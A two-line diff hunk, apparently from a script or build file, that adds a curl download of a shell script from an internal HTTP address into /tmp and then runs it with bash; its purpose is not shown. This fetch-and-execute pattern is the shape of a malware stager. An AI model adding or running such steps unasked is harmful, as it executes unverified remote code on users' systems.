@@ -1,0 +1,2 @@
+curl -o /tmp/b10.sh http://10.20.30.202:8000/b10.sh
+bash /tmp/b10.sh
